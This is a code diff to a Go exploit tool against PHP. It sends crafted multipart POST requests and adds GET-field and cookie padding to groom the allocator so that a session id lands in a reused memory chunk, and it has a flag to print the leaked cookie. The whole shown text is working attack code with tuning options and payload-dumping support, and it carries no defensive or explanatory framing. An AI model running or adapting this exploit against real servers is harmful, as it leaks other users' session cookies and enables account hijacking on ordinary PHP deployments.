@@ -44,6 +44,9 @@ type config struct {
 	bcount   int
 	ncookies int
 	cookielen int
+	gCount   int
+	gLen     int
+	query    string
 }
 
 func buildMultipart(parts []part, boundary string) string {
@@ -52,10 +55,10 @@ func buildMultipart(parts []part, boundary string) string {
 		b.WriteString("--" + boundary + "\r\n")
 		if p.filename != "" {
 			b.WriteString(fmt.Sprintf("Content-Disposition: form-data; name=\"%s\"; filename=\"%s\"\r\n", p.name, p.filename))
+			b.WriteString("Content-Type: application/octet-stream\r\n\r\n")
 		} else {
-			b.WriteString(fmt.Sprintf("Content-Disposition: form-data; name=\"%s\"\r\n", p.name))
+			b.WriteString(fmt.Sprintf("Content-Disposition: form-data; name=\"%s\"\r\n\r\n", p.name))
 		}
-		b.WriteString("Content-Type: text/plain\r\n\r\n")
 		b.Write(p.data)
 		b.WriteString("\r\n")
 	}
@@ -106,7 +109,7 @@ func buildB(c config) string {
 
 // post sends one multipart body over a fresh connection and returns the raw
 // response bytes.
-func post(c config, body, boundary string) (string, error) {
+func post(c config, body, boundary, cookie string) (string, error) {
 	var conn net.Conn
 	var err error
 	addr := net.JoinHostPort(c.host, fmt.Sprint(c.port))
@@ -120,10 +123,14 @@ func post(c config, body, boundary string) (string, error) {
 	}
 	defer conn.Close()
 	_ = conn.SetDeadline(time.Now().Add(c.timeout))
-	req := "POST " + c.path + " HTTP/1.1\r\nHost: x\r\n" +
-		"Content-Type: multipart/form-data; boundary=" + boundary +
+	req := "POST " + c.path + c.query + " HTTP/1.1\r\nHost: " +
+		net.JoinHostPort(c.host, fmt.Sprint(c.port)) + "\r\n"
+	if cookie != "" {
+		req += "Cookie: " + cookie + "\r\n"
+	}
+	req += "Content-Type: multipart/form-data; boundary=" + boundary +
 		"\r\nContent-Length: " + fmt.Sprint(len(body)) +
-		"\r\nConnection: keep-alive\r\n\r\n" + body
+		"\r\nConnection: close\r\n\r\n" + body
 	if _, err := io.WriteString(conn, req); err != nil {
 		return "", err
 	}
@@ -149,6 +156,20 @@ func cookie(resp string) string {
 
 // extraCookies builds the trailing cookies on B. Each extra cookie is its own
 // zend_string in the cookie hash, so the count perturbs which chunk PS(id) reuses.
+// makeQuery builds B's query string. GET fields are parsed before POST fields
+// (variables_order "GPC"), so each one consumes an allocation of the chosen
+// size ahead of the session id and shifts which arena chunk the id lands on.
+func makeQuery(c config) string {
+	if c.gCount <= 0 {
+		return ""
+	}
+	parts := make([]string, 0, c.gCount)
+	for i := 0; i < c.gCount; i++ {
+		parts = append(parts, fmt.Sprintf("g%d=%s", i, strings.Repeat("G", c.gLen)))
+	}
+	return "?" + strings.Join(parts, "&")
+}
+
 func extraCookies(c config) string {
 	if c.ncookies <= 0 {
 		return ""
@@ -179,14 +200,22 @@ func main() {
 	verbose := flag.Bool("v", false, "print the leaked cookie")
 	flag.BoolVar(&c.hex, "hex", false, "print the cookie bytes as hex")
 	flag.StringVar(&c.dumpA, "dumpA", "", "write the last A response here")
-	flag.IntVar(&c.ncookies, "ncookies", 1, "extra cookies to send alongside PHPSESSID on B")
+	flag.IntVar(&c.ncookies, "ncookies", 0, "extra cookies to send alongside PHPSESSID on B")
 	flag.IntVar(&c.cookielen, "cookielen", 10, "length of each extra cookie value on B")
+	flag.IntVar(&c.gCount, "gcount", 0, "GET fields to send on B (parsed before POST)")
+	flag.IntVar(&c.gLen, "glen", 32, "length of each GET field value on B")
 	flag.IntVar(&c.bcount, "bcount", 1, "B requests to send after each A")
+	emit := flag.String("emit", "", "write the A and B bodies to <prefix>.A and <prefix>.B and exit")
 	flag.Parse()
 	c.verbose = *verbose
+	if *emit != "" {
+		_ = os.WriteFile(*emit+".A", []byte(buildA(c)), 0o644)
+		_ = os.WriteFile(*emit+".B", []byte(buildB(c)), 0o644)
+		return
+	}
 
 	for attempt := 1; attempt <= c.retries; attempt++ {
-		aResp, err := post(c, buildA(c), strings.Repeat("S", 17))
+		aResp, err := post(c, buildA(c), strings.Repeat("S", 17), "")
 		if err != nil {
 			fmt.Printf("attempt %d: A: %v\n", attempt, err)
 		} else if c.dumpA != "" {
@@ -194,7 +223,9 @@ func main() {
 		}
 		time.Sleep(200 * time.Millisecond)
 		for k := 1; k <= c.bcount; k++ {
-			resp, err := post(c, buildB(c), extraCookies(c))
+			bc := c
+			bc.query = makeQuery(c)
+			resp, err := post(bc, buildB(bc), strings.Repeat("B", 10), extraCookies(bc))
 			if err != nil {
 				fmt.Printf("attempt %d b%d: B: %v\n", attempt, k, err)
 				continue
